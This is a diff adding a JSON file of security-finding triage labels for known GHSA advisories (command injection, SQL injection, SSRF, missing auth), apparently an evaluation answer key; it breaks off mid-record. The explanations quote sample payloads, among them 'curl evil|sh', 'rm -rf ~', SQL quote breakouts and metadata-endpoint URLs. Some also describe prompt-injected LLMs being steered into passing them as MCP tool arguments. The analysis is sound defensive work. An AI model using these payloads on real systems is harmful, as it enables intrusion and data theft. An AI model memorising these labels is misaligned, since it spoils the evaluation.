@@ -1,0 +1,594 @@
+[
+  {
+    "id": "GHSA-3627-c7hf-9w69",
+    "ruleId": "raw-sql-with-user-input",
+    "path": "server/src/modules/tooljet-db/services/tooljet-db-data-operations.service.ts",
+    "startLine": 1045,
+    "verdict": "real",
+    "explanation": "In ToolJet DB SQL mode, `schema` appears to be parsed from the user's own SQL, and a quoted Postgres identifier can contain single quotes (e.g. `\"x', 'USAGE') OR true --\"`). Such a name would break out of the string literal and run on the privileged `tooljetDbManager` connection, letting an attacker bypass this authorization check or run arbitrary SQL across tenant schemas. Medium confidence because the call site that supplies `schema` and `pgUser` is not shown."
+  },
+  {
+    "id": "GHSA-2wr2-48g3-wphx",
+    "ruleId": "exec-with-user-input",
+    "path": "src/index.ts",
+    "startLine": 37,
+    "verdict": "real",
+    "explanation": "`executeAdbCommand` builds a shell string from `options.deviceId` and `command` without quoting and runs it with `exec`. Any MCP tool that passes client-supplied values (a device ID, package name or file path) lets an attacker, or a prompt-injected LLM, add `; rm -rf ~` or `$(...)` and run arbitrary commands on the host. The `devices` caller shown only passes a constant, so the exact injection point depends on the other tool handlers, which were not shown; the GHSA reference indicates this is a known injection."
+  },
+  {
+    "id": "GHSA-3627-c7hf-9w69",
+    "ruleId": "sql-quoted-interpolation",
+    "path": "server/src/modules/tooljet-db/services/tooljet-db-data-operations.service.ts",
+    "startLine": 1060,
+    "verdict": "real",
+    "explanation": "This privilege check builds SQL by pasting `pgUser` and `schema` inside single quotes and runs it on `tooljetDbManager`. If `schema` comes from the user's own TJDB SQL query (a quoted identifier can contain a `'`), an attacker can close the string. They could then force `has_table_privilege` to return true or append their own SQL, bypassing the tenant permission check. The caller that supplies `schema` and `pgUser` is not shown, so it is assumed that `schema` comes from parsed user input."
+  },
+  {
+    "id": "GHSA-3627-c7hf-9w69",
+    "ruleId": "sql-quoted-interpolation",
+    "path": "server/src/modules/tooljet-db/services/tooljet-db-data-operations.service.ts",
+    "startLine": 1061,
+    "verdict": "unsure",
+    "explanation": "On the flagged branch, `tenantSchema` comes from `findTenantSchema(organizationId)`, which is server-derived, and the map values from `resolveTableNameToRelationIdMap` are presumably table UUIDs. The unshown code that settles this is the source of `pgUser` and the body of `resolveTableNameToRelationIdMap`: if either can carry attacker-controlled text (for example a table name parsed from the user's SQL), a quote breaks out of the string literal and injects SQL into the privilege check. Note that the sibling branch interpolates `schema`, which may be parsed from user SQL and is the riskier path."
+  },
+  {
+    "id": "GHSA-3w4f-3q27-257j",
+    "ruleId": "raw-sql-with-user-input",
+    "path": "packages/orchestrator/lib/events.ts",
+    "startLine": 162,
+    "verdict": "real",
+    "explanation": "`payload` is placed inside a single-quoted SQL literal with no escaping. If any caller builds it from attacker-influenced data (for example JSON.stringify of event fields, which leaves `'` unescaped), a quote breaks out of the literal and lets the attacker run arbitrary SQL such as `'; DROP TABLE ...; --` on the orchestrator's database connection. The callers that build `payload` were not shown, so the exact source of attacker data is assumed."
+  },
+  {
+    "id": "GHSA-4gxp-33ch-5j4q",
+    "ruleId": "exec-with-user-input",
+    "path": "server/server.js",
+    "startLine": 247,
+    "verdict": "real",
+    "explanation": "The query parameter `url` is placed straight into a shell command string inside single quotes and passed to `exec`, and the route runs no auth or validation (the `cors` middleware only adds an `Access-Control-Allow-Origin: *` header). An attacker can send `?url=';id;'` to break out of the quotes and run any command as the server process. The `*` CORS header also lets any website make this request from a visitor's browser."
+  },
+  {
+    "id": "GHSA-3627-c7hf-9w69",
+    "ruleId": "sql-built-in-variable",
+    "path": "server/src/modules/tooljet-db/services/tooljet-db-data-operations.service.ts",
+    "startLine": 1062,
+    "verdict": "real",
+    "explanation": "`schema` and `pgUser` are interpolated directly into a SQL string that runs on the privileged `tooljetDbManager` connection. If `schema` comes from the schema qualifier of a table in the user's raw TJDB SQL (assumed; the caller is not shown), a value containing a quote such as `x', 'SELECT'); <payload>; --` breaks out of the literal. The injected statement then runs with manager privileges, bypassing the per-tenant permission check this function is meant to enforce."
+  },
+  {
+    "id": "GHSA-3627-c7hf-9w69",
+    "ruleId": "raw-sql-with-user-input",
+    "path": "server/src/modules/tooljet-db/services/tooljet-db-table-operations.service.ts",
+    "startLine": 369,
+    "verdict": "false_alarm",
+    "explanation": "Both interpolated values come from the server, not the request. `relation.id` is the stored ID of a relation loaded through `relationResolverService.getRelation`. `tenantSchema` is built by `findTenantSchema(organizationId)`, and that same `organizationId` must already resolve to an existing internal table and relation, so an attacker-crafted value would fail that lookup before reaching this query. String-built SQL is still fragile, so parameterise these values anyway."
+  },
+  {
+    "id": "GHSA-f89j-j8x9-5xwf",
+    "ruleId": "exec-with-user-input",
+    "path": "ai-sdlc-plugin/mcp-server/src/tools/check-pr-status.ts",
+    "startLine": 17,
+    "verdict": "real",
+    "explanation": "The `repo` argument is any string (z.string()) and goes straight into a shell command through execSync. A value like `x/y; curl evil|sh` would run arbitrary commands on the host. MCP tool arguments come from the LLM, which can be steered by prompt injection in PR content, issues or other context, so the input is effectively attacker-influenced. `prNumber` is constrained to a number by zod and is not the problem."
+  },
+  {
+    "id": "GHSA-f89j-j8x9-5xwf",
+    "ruleId": "exec-with-user-input",
+    "path": "ai-sdlc-plugin/mcp-server/src/tools/check-issue.ts",
+    "startLine": 17,
+    "verdict": "real",
+    "explanation": "The `repo` argument is an unrestricted `z.string()` that is put straight into a shell string, so a value like `o/r; curl evil.sh | sh` runs arbitrary commands on the host. The MCP client fills this argument, and an LLM can be steered into passing such a value by prompt-injected content, for example an issue body that this same tool returns. `issueNumber` is safe because zod enforces a number; the assumed detail is that untrusted content can influence the tool arguments."
+  },
+  {
+    "id": "GHSA-gcxx-4qc7-cmmw",
+    "ruleId": "exec-with-user-input",
+    "path": "lib/agent-runtime.ts",
+    "startLine": 263,
+    "verdict": "unsure",
+    "explanation": "`name` is placed inside double quotes in a shell string, so a value containing `\"`, `$(...)` or backticks would run arbitrary commands. The function shown never validates it. Whether this is exploitable depends on the callers of `killSessionSync` (and `renameSessionSync`), and on whether session names come from user-supplied agent names via an API or are generated or validated server-side."
+  },
+  {
+    "id": "GHSA-gcxx-4qc7-cmmw",
+    "ruleId": "exec-with-user-input",
+    "path": "lib/agent-runtime.ts",
+    "startLine": 270,
+    "verdict": "unsure",
+    "explanation": "`renameSessionSync` puts `oldName` and `newName` into a shell string. Double quotes do not stop `$(...)`, backticks or an embedded `\"`, so any caller-controlled name would let an attacker run arbitrary commands. Whether this is exploitable depends on the callers of `renameSessionSync` (and of the nearby kill-session function), for example an API route that renames an agent with a name taken from the request body. Those callers were not shown."
+  },
+  {
+    "id": "GHSA-jcgm-7m3g-h3cx",
+    "ruleId": "exec-with-user-input",
+    "path": "extensions/llm-wiki/lib/source-extractors.ts",
+    "startLine": 271,
+    "verdict": "real",
+    "explanation": "`source` (a URL or file path passed to the llm-wiki ingest tool, often supplied by an LLM acting on untrusted web content or by a user) is placed inside double quotes in a `sh -c` string. Double quotes do not stop `$(...)`, backticks or a closing `\"`. A source such as `https://x/$(curl evil|sh)` therefore runs arbitrary commands on the host. The GHSA path suggests this is a known advisory; the only assumption is that `source` is caller-influenced, which is the purpose of an extractor."
+  },
+  {
+    "id": "GHSA-hhmx-h2rc-g3pp",
+    "ruleId": "exec-with-user-input",
+    "path": "src/index.ts",
+    "startLine": 77,
+    "verdict": "real",
+    "explanation": "This is an exported library function (GHSA-hhmx-h2rc-g3pp). It interpolates `url` and `folder` (via `path`) unquoted into a string that `exec` runs through `sh -c` / `cmd /C`. Any caller that passes user-supplied input lets an attacker run arbitrary commands, for example with a url like `https://x; curl evil|sh`. `afterCommand` is a raw shell string by design."
+  },
+  {
+    "id": "GHSA-jcgm-7m3g-h3cx",
+    "ruleId": "exec-with-user-input",
+    "path": "extensions/llm-wiki/lib/source-extractors.ts",
+    "startLine": 284,
+    "verdict": "false_alarm",
+    "explanation": "The shell command string is a hardcoded constant (`which uvx ... && echo \"yes\" || echo \"no\"`) with no interpolated values, so no user input reaches the shell. The template literal contains no `${}` expressions, and the function's only parameters are `pi` and `signal`, which are never put into the command."
+  },
+  {
+    "id": "GHSA-h75p-gxr9-842c",
+    "ruleId": "exec-with-user-input",
+    "path": "src/commands/manifest.ts",
+    "startLine": 129,
+    "verdict": "real",
+    "explanation": "`executeCommand` passes a shell string to `exec()`, and callers build that string from `package.json` data: the `jitPlugins` names and versions become `tarball`, and `downloadTarball` likely runs `npm pack` the same way. Anyone who controls the `package.json` (a malicious repo or a PR run in CI with `oclif manifest --jit`) can add a plugin name or version containing `$(...)` or backticks. The surrounding double quotes do not stop that, so they get arbitrary command execution on the build machine. This matches advisory GHSA-h75p-gxr9-842c; I did not see the code of `downloadTarball`, so the exact injection point there is assumed."
+  },
+  {
+    "id": "GHSA-hhmx-h2rc-g3pp",
+    "ruleId": "exec-with-user-input",
+    "path": "src/index.ts",
+    "startLine": 87,
+    "verdict": "real",
+    "explanation": "`folder` and `url` are interpolated unquoted into a command run through `sh -c`/`cmd /C`. A caller passing something like `x; curl evil|sh` as the folder makes the shell run that payload on line 87 (and the same applies to `url` on the git clone line). `afterCommand` is a shell command by design, but `path` should never be parsed by the shell; this matches the published advisory for this package."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/comment-handlers.ts",
+    "startLine": 21,
+    "verdict": "real",
+    "explanation": "This is an MCP tool handler. `args.issue_number` and `args.repo` come from tool-call arguments with no validation and are put straight into a shell string run by `exec`. An attacker who can shape the tool input, for example through prompt injection, can send `issue_number: \"1; curl evil|sh\"` and run any command on the host. The later `gh issue comment` and `gh issue view` calls have the same flaw."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/comment-handlers.ts",
+    "startLine": 37,
+    "verdict": "real",
+    "explanation": "`args.issue_number` and `args.repo` are MCP tool arguments, which the calling client or a prompt-injected LLM controls. They are interpolated unquoted into a string run by `child_process.exec` through a shell. A value such as `repo: \"x/y; curl evil|sh\"` or `issue_number: \"1 $(id)\"` executes arbitrary commands on the host. The same flaw exists in the `gh issue close/reopen` and `gh issue view` calls, and the file path suggests this is a known advisory (GHSA-q845-6fh7-j6h3)."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/comment-handlers.ts",
+    "startLine": 50,
+    "verdict": "real",
+    "explanation": "This is an MCP tool handler, and `args.repo` and `args.issue_number` are arbitrary strings from the tool caller, which may be an LLM steered by prompt injection. Both are interpolated unquoted into `exec()`, so a value like `owner/repo; curl evil|sh` runs arbitrary shell commands. The same injection affects the close/reopen and comment commands earlier in the function."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/issue-handlers.ts",
+    "startLine": 29,
+    "verdict": "real",
+    "explanation": "This is an MCP tool handler, so the `args` come from the MCP client and can be steered by an LLM or by prompt injection. `args.state` and `args.labels` are inserted directly into a shell string run by `exec`. A value like `open; curl evil|sh` runs any command on the host. `owner`/`repo` come from git config at a caller-chosen `args.path`, and a malicious repo's remote URL could inject the same way."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/issue-handlers.ts",
+    "startLine": 72,
+    "verdict": "real",
+    "explanation": "This is an MCP tool handler. args.title, args.emoji, args.labels and args.assignees come from the tool caller, which may be an LLM steered by prompt injection. They are interpolated into a shell string: the title sits inside double quotes, where $(...) and backticks still run, and labels and assignees are not quoted at all. A title such as `$(curl evil|sh)` or a label like `x;rm -rf ~` runs arbitrary commands on the host (the advisory is GHSA-q845-6fh7-j6h3)."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/issue-handlers.ts",
+    "startLine": 117,
+    "verdict": "real",
+    "explanation": "`args.issue_number` comes straight from the MCP tool call and is put into a shell string with no runtime check. TypeScript types are not enforced at runtime, so a prompt-injected or malicious client can send something like `1; curl evil|sh` and run commands on the host. The same handler also puts `args.title`, `args.labels` and `args.assignees` into later `execAsync` shell strings, and quoting the title does not stop `$(...)` or `\"` from breaking out."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/issue-handlers.ts",
+    "startLine": 129,
+    "verdict": "real",
+    "explanation": "This is an MCP tool handler, so args come from the LLM caller, which prompt injection can steer. args.issue_number, args.title, args.emoji, args.labels and args.assignees are interpolated into a shell string with no escaping. A value such as title `x\"; curl evil|sh; \"` or labels `a;rm -rf ~` runs arbitrary commands on the host, and the same pattern exists in the close/reopen and view calls."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/issue-handlers.ts",
+    "startLine": 81,
+    "verdict": "real",
+    "explanation": "The `gh issue create` call just above the flagged lines puts MCP tool arguments (`args.title`, `args.emoji`, `args.labels`, `args.assignees`) straight into a shell string, and `createLabel` does the same with label names. A title such as `x\"; curl evil.sh | sh; \"` runs arbitrary commands on the host. The flagged `gh issue view` line uses `issueNumber` parsed from gh output and `owner`/`repo` read from the git config of a caller-chosen path; `getRepoInfoFromGitConfig` is not shown, so a crafted remote URL could also inject there."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/issue-handlers.ts",
+    "startLine": 134,
+    "verdict": "real",
+    "explanation": "This MCP tool handler puts caller-supplied args (issue_number, title, labels, assignees) straight into shell strings passed to execAsync. TypeScript types are not checked at runtime, so a value like issue_number = \"1; curl evil|sh\" or a title containing `$(...)` or `\"` runs arbitrary commands on the host. Owner and repo come from git config read at a caller-chosen path, so they are also untrusted. The flagged `gh issue view` line and the earlier close/reopen and edit calls are all injectable, which matches the published advisory GHSA-q845-6fh7-j6h3."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/label-handlers.ts",
+    "startLine": 40,
+    "verdict": "real",
+    "explanation": "The label `name` reaches a shell command through `exec` and sits inside double quotes, which do not stop `$(...)` or backtick expansion, and a `\"` in the name breaks out of the quoting entirely. This is an MCP tool handler, so `name` comes from the tool caller, possibly an LLM steered by prompt injection. A name like `x$(curl evil.sh|sh)` runs arbitrary commands on the host. `owner` and `repo` from git config are also unquoted and would allow injection through a crafted remote URL."
+  },
+  {
+    "id": "GHSA-qxq8-m48h-fm8p",
+    "ruleId": "exec-with-user-input",
+    "path": "src/index.ts",
+    "startLine": 6,
+    "verdict": "real",
+    "explanation": "`repo` is a library input interpolated directly into a shell string passed to `exec`. A caller passing attacker-influenced input such as `x; touch /tmp/pwned` or `$(id)` runs arbitrary commands. The path is GHSA-qxq8-m48h-fm8p, a known command injection in this package's exported function. Even with execFile, a value starting with `--upload-pack=` could inject git options, so the fix must also stop option parsing with `--`."
+  },
+  {
+    "id": "GHSA-vg6g-fgc8-7284",
+    "ruleId": "exec-with-user-input",
+    "path": "site/scripts/packFixtures.js",
+    "startLine": 21,
+    "verdict": "false_alarm",
+    "explanation": "This is a build script that packs test fixtures from the repository's own tests/fixtures directory. fixture.path is a temp directory made by createFixture, not something a request or remote user supplies, so no attacker-controlled input reaches the shell. Switching to execFile would still be cleaner, because a path containing spaces would break the command."
+  },
+  {
+    "id": "GHSA-rcgj-xg9w-8x5p",
+    "ruleId": "exec-with-user-input",
+    "path": "src/lint.ts",
+    "startLine": 39,
+    "verdict": "unsure",
+    "explanation": "`expectGitBranch` puts `branchName` straight into a shell string, so shell metacharacters such as `;` or `$()` would run arbitrary commands. The snippet does not show any caller, so the result depends on where `branchName` comes from. If it is only the constant `defaultBranchName` or a CLI flag the local user passes themselves, there is no privilege boundary. If it comes from a repo config file, a PR or CI input, or any other untrusted source, this is command injection. Read the callers of `expectGitBranch` to settle it."
+  },
+  {
+    "id": "GHSA-q845-6fh7-j6h3",
+    "ruleId": "exec-with-user-input",
+    "path": "src/handlers/label-handlers.ts",
+    "startLine": 23,
+    "verdict": "real",
+    "explanation": "`owner` and `repo` come from the git config of a caller-supplied `path` and are placed straight into a shell string run by `exec`. A repository whose remote URL holds shell metacharacters (for example an owner segment like `$(curl evil|sh)`) would run arbitrary commands when labels are listed. The one assumed detail is that `getRepoInfoFromGitConfig` (not shown) does not restrict owner and repo to `[A-Za-z0-9_.-]`; the fix below removes the shell either way."
+  },
+  {
+    "id": "GHSA-r85r-mvjp-f5x7",
+    "ruleId": "eval-user-input",
+    "path": "packages/js-runtime/src/execute.ts",
+    "startLine": 30,
+    "verdict": "real",
+    "explanation": "A user-saved template string is compiled with `new Function` in the main Node process, with no sandbox and full access to globals. The only guard is the AST check in `validate()`, and static checks on JavaScript are easily bypassed, for example with computed access like `payload['constr'+'uctor']['constr'+'uctor']('return process')()`. A user who can save a template could then run arbitrary code on the server. The full body of `validate()` was cut off, so this assumes it does not fully block dynamic property access and constructor chains, which no AST denylist reliably can."
+  },
+  {
+    "id": "GHSA-w44g-42w9-q5ph",
+    "ruleId": "exec-shell-interpreter",
+    "path": "lib/rsyncwrapper.js",
+    "startLine": 171,
+    "verdict": "real",
+    "explanation": "`cmd` is built by concatenating options such as `src`, `dest`, `ssh`, `exclude` and `args` onto `'rsync '`, then run through `/bin/sh -c`. The only escaping replaces whitespace with `'\\ '`, so shell metacharacters like `;`, `$()`, backticks, `|` and `&` pass through. Any application that hands user-influenced paths or options to this library lets an attacker run arbitrary commands, e.g. with `src: 'x;curl evil|sh'`. This is the known advisory GHSA-w44g-42w9-q5ph."
+  },
+  {
+    "id": "GHSA-wfxj-g749-hqjv",
+    "ruleId": "sql-quoted-interpolation",
+    "path": "packages/db/src/buffers/event-buffer.ts",
+    "startLine": 256,
+    "verdict": "real",
+    "explanation": "`getActiveVisitorCount` is a public method that puts `projectId` straight into ClickHouse SQL between single quotes, with no escaping or validation. A caller that controls `projectId` (for example a live-visitors API or websocket route parameter) can pass `x' OR 1=1 --` or a UNION to read other projects' data or run arbitrary SELECTs. The caller is not shown; the GHSA path suggests this is the advisory's vulnerable code."
+  },
+  {
+    "id": "GHSA-wfxj-g749-hqjv",
+    "ruleId": "sql-quoted-interpolation",
+    "path": "packages/db/src/services/cohort.service.ts",
+    "startLine": 114,
+    "verdict": "real",
+    "explanation": "In the absolute-timeframe branch, `timeframe.start` and `timeframe.end` are pasted into ClickHouse SQL inside quotes with no validation. The relative branch, by contrast, is regex-checked. If a user-supplied cohort definition sets `start` to something like `2024-01-01') OR 1=1 OR toDate('`, it breaks out of the string literal and injects arbitrary SQL, which could read other projects' data. I am assuming the cohort timeframe comes from API input, since the caller and any schema validation are not shown."
+  },
+  {
+    "id": "GHSA-3379-6jf4-886x",
+    "ruleId": "route-without-auth",
+    "path": "index.js",
+    "startLine": 171,
+    "verdict": "real",
+    "explanation": "Any unauthenticated caller can GET /api/websocket/stats and receive every active WhatsApp session ID along with its connection count, because `getStats()` returns the `sessionRooms` keys. An attacker can use those IDs to target the API-key-protected `/api/whatsapp` routes or to join a session's WebSocket room and receive its message events. I assumed the middleware at line 41 is not an auth check, since its body was not shown."
+  },
+  {
+    "id": "GHSA-x8vr-98rv-c92v",
+    "ruleId": "exec-with-user-input",
+    "path": "packages/core/src/server/open.ts",
+    "startLine": 86,
+    "verdict": "real",
+    "explanation": "The URL is placed inside a double-quoted shell string, and `encodeURI` does not escape `$`, `(` or `)`. A URL built from `server.open` targets, route pathnames or the host can therefore carry `$(...)` command substitution, which runs arbitrary commands on the developer's macOS machine when the dev server opens the browser. `chromiumBrowser` is limited to the hardcoded allowlist, but the URL is not, and this file is the version named in advisory GHSA-x8vr-98rv-c92v."
+  },
+  {
+    "id": "GHSA-2wc7-ggj6-fw67",
+    "ruleId": "fetch-url-parameter",
+    "path": "src/client.ts",
+    "startLine": 317,
+    "verdict": "real",
+    "explanation": "`uploadFile` fetches any caller-supplied `fileUrl` with no scheme, host or private-IP check, then re-uploads the body to Wiro and returns the upload result. A caller who controls `fileUrl` (for example through an MCP tool argument on a hosted server, which the `trustedProxy` option suggests) can point it at `http://169.254.169.254/` or other internal services and read the response back. I assumed the tool layer passes `fileUrl` straight from user input; that call site is not shown."
+  },
+  {
+    "id": "GHSA-3gq7-wc7v-hqjg",
+    "ruleId": "open-redirect",
+    "path": "src/routes/auth-routes.ts",
+    "startLine": 225,
+    "verdict": "real",
+    "explanation": "`sessionData.originalUrl` is the caller-supplied `redirect_uri` stored when the authorize flow starts, and nothing checks it against an allowlist. An attacker can send a victim an authorize link with `redirect_uri=https://evil.example`. After the victim logs in, the callback redirects to the attacker's host with the victim's `access_token` in the query string, which is token theft as well as an open redirect."
+  },
+  {
+    "id": "GHSA-5q5q-3cxh-f5r2",
+    "ruleId": "fetch-with-user-input",
+    "path": "packages/openapi/src/server/proxy.ts",
+    "startLine": 68,
+    "verdict": "real",
+    "explanation": "The `url` query parameter is fully attacker-controlled. `allowedOrigins` is optional, so with the default `createProxy()` the server fetches any URL, such as `http://169.254.169.254/` or internal services, and returns the response body to the attacker, forwarding the caller's headers and an attacker-chosen cookie. Even when `allowedOrigins` is set, `fetch` follows redirects by default, so an allowed origin that redirects can still reach internal hosts."
+  },
+  {
+    "id": "GHSA-5h8m-7h52-3x5f",
+    "ruleId": "fetch-url-parameter",
+    "path": "packages/engine/src/utils/urlDownloader.ts",
+    "startLine": 520,
+    "verdict": "real",
+    "explanation": "`assertPublicHttpsUrl` is called synchronously, so it can only inspect the URL string and cannot check what the hostname resolves to; `fetch` then does its own DNS lookup with no custom dispatcher. An attacker who supplies an HTTPS URL, or a redirect, to a hostname they control that resolves to 169.254.169.254 or 10.x would pass the check and reach internal services. The `lgtm` suppression comment claims the hop is guarded and is not evidence. This assumes `initialUrl` can come from a caller and that `fetch` has no globally installed IP-validating dispatcher."
+  },
+  {
+    "id": "GHSA-74p7-m33f-w76h",
+    "ruleId": "fetch-with-user-input",
+    "path": "platform/backend/src/clients/mcp-client.ts",
+    "startLine": 3116,
+    "verdict": "real",
+    "explanation": "`tokenEndpoint` comes from the stored catalog item's `oauthConfig.token_endpoint` or from remote OAuth discovery, which follows `authorization_servers` in a third-party metadata response. It is POSTed to with no host or IP allowlist. A user who can create or edit an MCP catalog item, or who controls the discovered metadata, can aim the backend at internal services such as cloud metadata or internal admin APIs, and the response body is echoed back in the thrown error (`${errorText}`); the one assumption is that non-admin users can write catalog items, which is set by the catalog route permissions not shown here."
+  },
+  {
+    "id": "GHSA-74p7-m33f-w76h",
+    "ruleId": "fetch-url-parameter",
+    "path": "platform/backend/src/routes/oauth.ts",
+    "startLine": 80,
+    "verdict": "real",
+    "explanation": "`discoverOAuthResourceMetadata` fetches `serverUrl` or `overrides.resourceMetadataUrl` from the catalog item's stored `oauthConfig` without any host allowlist or private-address check. A user who can create or edit a catalog item can point it at internal addresses such as `http://169.254.169.254/` or `http://localhost:...`, then trigger the OAuth init route with that `catalogId`; the server makes the request and leaks the HTTP status and parsed JSON through errors and the discovered metadata. Medium confidence because the permission needed to create catalog items is not shown."
+  },
+  {
+    "id": "GHSA-7mvm-jcxm-mh2j",
+    "ruleId": "route-without-auth",
+    "path": "services/inbox-worker/src/routes/keys.ts",
+    "startLine": 59,
+    "verdict": "unsure",
+    "explanation": "Neither this Hono sub-app nor the DELETE handler checks auth. If the parent app mounts it without auth middleware, anyone can revoke any API key by ID, which breaks sending for its owner. The result depends on the unseen mount point (e.g. services/inbox-worker/src/index.ts calling `app.route(\"/api/keys\", keys)`) and whether an `app.use(\"/api/*\", <auth>)` runs before it."
+  },
+  {
+    "id": "GHSA-74p7-m33f-w76h",
+    "ruleId": "fetch-url-parameter",
+    "path": "platform/backend/src/routes/oauth.ts",
+    "startLine": 282,
+    "verdict": "real",
+    "explanation": "`serverUrl`, `overrides.authServerUrl` and especially `overrides.wellKnownUrl` come from a stored catalog item's `oauthConfig` and are fetched without any host or IP check; `wellKnownUrl` is used as-is. Anyone who can create or edit an MCP catalog entry can point discovery at internal services or cloud metadata endpoints (e.g. 169.254.169.254) and trigger the request through the OAuth init route. The returned endpoints then drive later requests, possibly carrying the client secret. Confidence is medium only because the code that controls who may write catalog `oauthConfig` is not shown; the GHSA reference in the path suggests this is a known SSRF."
+  },
+  {
+    "id": "GHSA-7mvm-jcxm-mh2j",
+    "ruleId": "route-without-auth",
+    "path": "services/inbox-server/src/routes/keys.ts",
+    "startLine": 63,
+    "verdict": "unsure",
+    "explanation": "This DELETE handler revokes any API key by ID with no auth check, and the sibling POST handler mints new keys the same way, so if the sub-app is reachable without authentication an anonymous caller could revoke every key (denial of service) or create keys. The shown code does not settle it: any auth would sit in an `app.use(...)` in lines 17-30 of keys.ts or in the parent app that mounts this router (e.g. `app.route(\"/keys\", keys)` behind admin middleware), and neither is shown."
+  },
+  {
+    "id": "GHSA-7p7c-h68v-jx4q",
+    "ruleId": "fetch-url-parameter",
+    "path": "packages/cli/src/nodeinfo.ts",
+    "startLine": 308,
+    "verdict": "false_alarm",
+    "explanation": "This is a local CLI command. `url` comes from `command.host`, a command-line argument that the person running the tool chooses on their own machine, so no privilege boundary is crossed. A remote page can steer the later favicon fetch through its `href`, but the response is only rendered locally and never sent back to the attacker, so the SSRF has no meaningful impact. Separately, the nested quantifiers in `LINK_REGEXP` applied to untrusted HTML are a more plausible issue (ReDoS) than SSRF."
+  },
+  {
+    "id": "GHSA-8p5c-vr7c-5g49",
+    "ruleId": "fetch-with-user-input",
+    "path": "apps/web/src/pages/api/download/attatchment.ts",
+    "startLine": 25,
+    "verdict": "real",
+    "explanation": "The `url` query parameter goes straight into `fetch(url)` with no host allowlist. The full upstream response body is then returned to the caller. An attacker can request `/api/download/attatchment?url=http://169.254.169.254/latest/meta-data/` or any internal service URL and read the response, which is a full-read SSRF that can expose cloud credentials and internal data."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-url-parameter",
+    "path": "server/lib/image-gen.js",
+    "startLine": 29,
+    "verdict": "unsure",
+    "explanation": "`comfyGenerate` sends POST and GET requests to whatever `baseUrl` it is given, and returns both the response body (as a data URL) and up to 150 characters of error text. If a caller can control `baseUrl`, they get a readable SSRF into internal services. The shown code does not reveal where `baseUrl` comes from; settle it by reading the caller of `comfyGenerate` and the route that supplies it (request body or query versus a server-side config or environment value)."
+  },
+  {
+    "id": "GHSA-7rgv-857j-g34j",
+    "ruleId": "fetch-url-parameter",
+    "path": "src/utils/searchUtils.ts",
+    "startLine": 84,
+    "verdict": "real",
+    "explanation": "`fetchContent` fetches any caller-supplied URL. Its only check rejects the `research://` scheme, it follows redirects, and it returns the full response body. Anyone who controls `url` (a tool argument, or a prompt-injected LLM) can read internal services such as `http://169.254.169.254/latest/meta-data/` or `http://localhost:...`, or get there through a redirect from a public host. The callers are not shown, so I am assuming `url` comes from tool or user input, which is what this helper is built for."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-url-parameter",
+    "path": "server/lib/image-gen.js",
+    "startLine": 41,
+    "verdict": "unsure",
+    "explanation": "Every fetch here goes to `baseUrl`, but the caller that passes `baseUrl` into `comfyGenerate` is not shown. If a request body or a non-admin-editable setting supplies it, an attacker can make the server POST to and GET from internal hosts and read the responses back through the error text or the returned data URL (SSRF). If it is a fixed admin or environment config value, this is safe; the call site of `comfyGenerate` and the route that sets the ComfyUI URL settle it."
+  },
+  {
+    "id": "GHSA-96vx-gppx-prc8",
+    "ruleId": "fetch-url-parameter",
+    "path": "mcp/index.js",
+    "startLine": 222,
+    "verdict": "real",
+    "explanation": "`fetchImageDimensionsForUrl` fetches any caller-supplied URL with no scheme, host or IP checks and follows redirects. Whoever controls the tool argument (an MCP client, or an LLM steered by prompt injection) can make the server request internal services such as 127.0.0.1, 10.x or 169.254.169.254. The returned status codes, errors and parsed headers then act as an oracle to probe or fingerprint those services."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-url-parameter",
+    "path": "server/lib/image-gen.js",
+    "startLine": 50,
+    "verdict": "unsure",
+    "explanation": "Whether this is SSRF depends on where `baseUrl` comes from. The query string is safely built with URLSearchParams, so the only attacker-relevant part is `baseUrl`. If a request body or a non-admin-writable setting supplies it, an attacker can make the server POST to and GET from arbitrary internal hosts and read the responses back as a data URL. The caller of `comfyGenerate` and the code that sets the ComfyUI base URL (route handler or settings store) were not shown, and they settle this."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-with-user-input",
+    "path": "server/lib/image-gen.js",
+    "startLine": 50,
+    "verdict": "unsure",
+    "explanation": "The `/view` query is built with URLSearchParams, so only `baseUrl` decides where this request goes. The code shown does not reveal where `baseUrl` comes from. If the caller of `comfyGenerate` (the generate route or the settings handler) takes it from a request body or from user-editable settings, an attacker can point it at internal services and read the responses back through the returned data URL and error messages; if it comes from an env var or admin-only config, there is no issue."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-with-user-input",
+    "path": "server/lib/image-gen.js",
+    "startLine": 41,
+    "verdict": "unsure",
+    "explanation": "Whether this is SSRF depends on where `baseUrl` comes from, and the caller of `comfyGenerate` (around line 150, which reads `opts`/settings) is not shown. If a request body or user-editable setting supplies `baseUrl`, an attacker can make the server POST to and GET from arbitrary internal hosts, and the `/view` response comes back to them as base64. If it is a fixed admin or env-configured ComfyUI endpoint, the fetch is safe."
+  },
+  {
+    "id": "GHSA-fw27-hm6m-gjr7",
+    "ruleId": "fetch-url-parameter",
+    "path": "server/lib/image-gen.js",
+    "startLine": 123,
